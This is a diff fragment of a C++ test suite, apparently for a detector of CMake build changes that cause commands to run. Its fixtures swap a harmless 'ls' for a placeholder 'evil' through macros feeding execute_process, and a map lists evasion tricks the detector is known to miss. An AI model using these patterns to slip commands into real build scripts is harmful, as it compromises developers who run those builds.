+    {"value that another macro replaces", {{"CMakeLists.txt", "project(x)\ninclude(f.cmake)\ninclude(g.cmake)\nrun(a.c)\n"}, {"f.cmake", "macro(other)\nset(_f ${W})\nendmacro()\nmacro(run a)\nset(_f \"${a}\")\nother()\nexecute_process(COMMAND ${_f})\nendmacro()\n"}, {"g.cmake", "set(W ls)\n"}}, {{"CMakeLists.txt", "project(x)\ninclude(f.cmake)\ninclude(g.cmake)\nrun(a.c)\n"}, {"f.cmake", "macro(other)\nset(_f ${W})\nendmacro()\nmacro(run a)\nset(_f \"${a}\")\nother()\nexecute_process(COMMAND ${_f})\nendmacro()\n"}, {"g.cmake", "set(W evil)\n"}}},
+};
+// Changes that have nothing to do with a command, and must not be reported
+const std::vector<Trick> nothings{
+    {"value that a macro replaces before it uses it", {{"CMakeLists.txt", "project(x)\ninclude(f.cmake)\ninclude(g.cmake)\nrun(a.c)\n"}, {"f.cmake", "macro(other)\nset(_f \"${ARGN}\")\nendmacro()\nmacro(run a)\nset(_f \"${a}\")\nexecute_process(COMMAND ${_f})\nendmacro()\n"}, {"g.cmake", "other(ls)\n"}}, {{"CMakeLists.txt", "project(x)\ninclude(f.cmake)\ninclude(g.cmake)\nrun(a.c)\n"}, {"f.cmake", "macro(other)\nset(_f \"${ARGN}\")\nendmacro()\nmacro(run a)\nset(_f \"${a}\")\nexecute_process(COMMAND ${_f})\nendmacro()\n"}, {"g.cmake", "other(evil)\n"}}},
 };
 const char* outcome(const Report& r) {
     if (!r.findings.empty()) return "found";
@@ -3900,7 +4422,8 @@ void spellAnother(const std::string& how) {
 
 int tryTricks() {
     // these are known, the README says so
-    const std::map<std::string, std::string> known{{"package that is only downloaded", "named"}, {"C# without a project: package", "named"}, {"package in a list", "named"}, {"build files of a package that were left out", "listed"}, {"preset that was switched off", "listed"},
+    const std::map<std::string, std::string> known{{"package that is only downloaded", "named"}, {"file that a macro brings in", "listed"}, {"folder that a function adds", "listed"}, {"folder that a loop adds", "listed"}, {"file that a macro brings in, out of a variable", "listed"}, {"file behind one that is brought in now", "listed"}, {"value that a macro replaces before it uses it", "missed"},
+        {"C# without a project: package", "named"}, {"package in a list", "named"}, {"build files of a package that were left out", "listed"}, {"preset that was switched off", "listed"},
         {"folder of the repository where nothing looked for plug-ins", "listed"}, {"plug-in with a command that another plug-in switches on", "listed"},
         {"library function of CMake that runs things", "missed"}, {"triplet in a variable", "listed"}, {"run command", "missed"},
         {"event switched on", "listed"}, {"condition switched on", "listed"}, {"target hooked into the build", "listed"},
@@ -3938,6 +4461,7 @@ int tryTricks() {
         if (o != (k == known.end() ? "found" : k->second)) { ++wrong; std::cout << "NOT EXPECTED: "; }
         std::cout << o << "\t" << t.what << "\n";
     }
+    for (auto& t : nothings) if (const std::string o = tried(t.before, t.after); o != "missed") { ++wrong; std::cout << "NOT EXPECTED: " << o << "\t" << t.what << "\n"; }
     for (auto& [o, n] : sum) std::cerr << o << "\t" << n << "\n";
     return wrong;
 }
